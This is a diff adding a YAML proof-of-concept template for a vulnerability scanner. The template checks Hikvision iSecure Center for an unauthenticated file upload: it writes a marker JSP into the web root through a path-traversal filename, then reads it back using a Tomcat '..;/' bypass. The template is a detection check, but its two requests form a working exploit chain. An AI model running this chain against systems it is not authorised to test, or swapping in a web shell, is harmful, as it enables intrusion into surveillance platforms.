@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3082
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /svm/api/external/report
+    Headers: 'Content-Type: multipart/form-data; boundary=00content0boundary00'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="file"; filename="../../../../../../../../../../../../../opt/hikvision/web/components/tomcat85linux64.1/webapps/eportal/tsread4831.jsp"
+      Content-Type: application/zip
+
+      <%out.print("tsstest123");%>
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /portal/ui/login/..;/..;/tsread4831.jsp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 78
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康威视 综合安防管理平台 iSecureCenter svm文件上传漏洞
+    Description: |-
+      HIKVISION iSecure Center综合安防管理平台是一套“集成化”、“智能化”的平台，通过接入视频监控、一卡通、停车场、报警检测等系统的设备，获取边缘节点数据，实现安防信息化集成与联动，以电子地图为载体，融合各系统能力实现丰富的智能应用。HIKVISION iSecure Center平台基于“统一软件技术架构”先进理念设计，采用业务组件化技术，满足平台在业务上的弹性扩展。该平台适用于全行业通用综合安防业务，对各系统资源进行了整合和集中管理，实现统一部署、统一配置、统一管理和统一调度。海康威视isecure center 综合安防管理平台svm存在任意文件上传漏洞
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：公知利用特征：海康威视iSecure Center综合安防管理平台/svm/api/external/report接口未授权任意文件上传，filename路径遍历写入eportal应用目录，再经Tomcat /..;/ 分号绕过回读执行；原文上传new.jsp（输出test）并以/portal/ui/login/..;/..;/new.jsp访问回显，此处仅把输出串固定为标记tsstest123（标记不在任何请求URL中）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 查询语法：** app.name=="Hikvision 海康威视 iSecure Center"
+  en:
+    Name: Hikvision Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Hikvision
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/sa6h4mqoa7xxtolm
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
